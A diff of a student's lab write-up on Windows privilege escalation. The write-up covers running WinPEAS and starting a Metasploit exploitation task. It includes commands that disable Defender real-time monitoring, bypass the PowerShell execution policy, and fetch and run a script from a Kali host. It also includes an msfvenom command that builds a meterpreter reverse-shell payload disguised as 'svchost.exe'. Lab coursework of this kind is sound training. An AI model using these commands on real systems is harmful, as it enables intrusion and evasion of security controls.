@@ -1,4 +1,4 @@
-## Task 1
+## Task 1 - WinPEAS set up
 **Screenshot of WinPEAS banner and initial execution**<br>
 <img width="718" height="438" alt="{2BCED74F-F370-4100-B2A0-FD9A7BB89648}" src="https://github.com/user-attachments/assets/3b225e17-d423-42fc-9dbc-c95ccd7df0c5" /><br>
 **Screenshot of the color-coded output summary**<br>
@@ -10,15 +10,16 @@
 I could not download winPEAS.ps1 on windows because it kept flagging it as a virus so I used my kali machine to download it instead.<br>
 To get it to my windows machine I opened a connection on port 8000 and curled it from my windows machine.<br>
 **Commands:**<br>
-ON KALI:
-* python3 -m http.server 8000 (starts a connection)<br> 
+ON KALI:<br>
+```python3 -m http.server 8000```<br> 
 
-ON WIN: 
-* Set-MpPreference -DisableRealtimeMonitoring $true (allows winPEAS.ps1 to download)<br>
-* curl.exe http://10.0.17.39:8000/winPEAS.ps1 -o winPEAS.ps1 (connects and downloads winPEAS.ps1)<br>
-* Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser<br>
-* .\winPEAS.ps1 | Tee-Object -FilePath winpeas_output_[name].txt
-
+ON WIN: <br>
+```
+Set-MpPreference -DisableRealtimeMonitoring $true 
+curl.exe http://10.0.17.39:8000/winPEAS.ps1 -o winPEAS.ps1 
+Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser
+.\winPEAS.ps1 | Tee-Object -FilePath winpeas_output_[name].txt
+```
 ### Questions to Answer:<br>
 **What hash algorithm does WinPEAS use for verification? What is the file hash?**<br>
 * Algorithm: SHA256<br>
@@ -37,7 +38,7 @@ General info:<br>
 Kali IP: 10.0.17.39<br>
 Windows IP: 10.0.17.56<br>
 
-## Task 2
+## Task 2 - Make VM vulnerable
 **1. Document the bypass method.**<br>
 * Gave Bypass to CurrentUser only because it has a minimal footprint.<br>
 
@@ -48,6 +49,13 @@ Windows IP: 10.0.17.56<br>
 
 [[10 vulnerabilities]]:<br>
 ^ Moved because it was big and ugly
-## Task 3 - WinPEAS not working
+## Task 3 - WinPEAS finds vulnerabilities
+* Not working so will skip (for now)<br>
 
-## Task 4
+## Task 4 - Exploitation
+**Objective:** Create a payload with msfvenom, start a Metasploit listener, and Elevate ‘champuser’ to the SYSTEM context.<br>
+
+### Creating a Rat
+```msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe > svchost.exe```<br>
+IP=10.0.17.39<br>
+PORT=4444<br>
